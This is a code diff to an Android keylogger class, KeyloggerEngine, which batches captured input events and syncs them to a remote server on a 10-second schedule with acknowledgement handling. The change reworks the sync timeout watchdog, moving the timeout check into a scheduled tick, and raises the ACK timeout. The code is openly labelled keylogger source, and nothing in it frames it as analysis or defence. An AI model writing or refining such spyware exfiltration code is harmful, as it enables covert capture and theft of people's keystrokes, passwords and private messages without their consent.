@@ -1,8 +1,6 @@
 package com.fason.app.engine.keylogger;
 
 import android.content.Context;
-import android.os.Handler;
-import android.os.Looper;
 import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
 
@@ -24,7 +22,7 @@ public final class KeyloggerEngine {
     private static final String TAG = "KeyloggerEngine";
     private static final int BATCH_SIZE = 100;
     private static final long SYNC_INTERVAL_MS = 10_000;
-    private static final long ACK_TIMEOUT_MS = 15_000;
+    private static final long ACK_TIMEOUT_MS = 20_000;
 
     public interface SyncSink {
 
@@ -35,7 +33,6 @@ public final class KeyloggerEngine {
     private final KeyloggerTracker tracker;
     private final ScheduledExecutorService scheduledExec =
             Threads.scheduledDaemon("keylogger-sync");
-    private final Handler watchdogHandler = new Handler(Looper.getMainLooper());
 
     private final AtomicBoolean active = new AtomicBoolean(false);
     private final AtomicBoolean syncInProgress = new AtomicBoolean(false);
@@ -43,7 +40,7 @@ public final class KeyloggerEngine {
 
     private volatile ScheduledFuture<?> syncTask;
     private volatile SyncSink syncSink;
-    private volatile Runnable pendingWatchdog;
+    private volatile long syncStartedAt;
 
     public KeyloggerEngine(@NonNull Context ctx) {
         Context appCtx = ctx.getApplicationContext();
@@ -68,7 +65,7 @@ public final class KeyloggerEngine {
         } else if (!active && wasActive) {
             stopSyncTask();
 
-            scheduledExec.execute(this::syncToServer);
+            syncToServer();
         }
     }
 
@@ -151,18 +148,7 @@ public final class KeyloggerEngine {
             payload.put("dbIds", dbIds);
             payload.put("timestamp", System.currentTimeMillis());
 
-            final long startedAt = System.currentTimeMillis();
-
-            final Runnable watchdog =
-                    () -> {
-                        if (syncInProgress.get()
-                                && System.currentTimeMillis() - startedAt >= ACK_TIMEOUT_MS) {
-                            Log.w(TAG, "Sync ACK timeout, releasing in-progress flag");
-                            syncInProgress.set(false);
-                        }
-                    };
-            pendingWatchdog = watchdog;
-            watchdogHandler.postDelayed(watchdog, ACK_TIMEOUT_MS);
+            syncStartedAt = System.currentTimeMillis();
 
             sink.emitBatch(payload);
         } catch (Exception e) {
@@ -173,11 +159,6 @@ public final class KeyloggerEngine {
 
     public void markSynced(@Nullable JSONArray dbIds) {
 
-        Runnable wd = pendingWatchdog;
-        if (wd != null) {
-            watchdogHandler.removeCallbacks(wd);
-            pendingWatchdog = null;
-        }
         if (dbIds == null || dbIds.length() == 0) {
             syncInProgress.set(false);
             return;
@@ -198,12 +179,6 @@ public final class KeyloggerEngine {
         active.set(false);
         stopSyncTask();
 
-        Runnable wd = pendingWatchdog;
-        if (wd != null) {
-            watchdogHandler.removeCallbacks(wd);
-            pendingWatchdog = null;
-        }
-
         try {
             syncToServer();
         } catch (Exception ignored) {
@@ -219,10 +194,19 @@ public final class KeyloggerEngine {
         if (syncTask != null && !syncTask.isDone()) return;
         syncTask =
                 scheduledExec.scheduleWithFixedDelay(
-                        this::syncToServer,
+                        this::syncTick,
                         SYNC_INTERVAL_MS,
                         SYNC_INTERVAL_MS,
                         TimeUnit.MILLISECONDS);
+    }
+
+    private void syncTick() {
+        if (syncInProgress.get()
+                && System.currentTimeMillis() - syncStartedAt >= ACK_TIMEOUT_MS) {
+            Log.w(TAG, "Sync ACK timeout, releasing in-progress flag");
+            syncInProgress.set(false);
+        }
+        syncToServer();
     }
 
     private void stopSyncTask() {
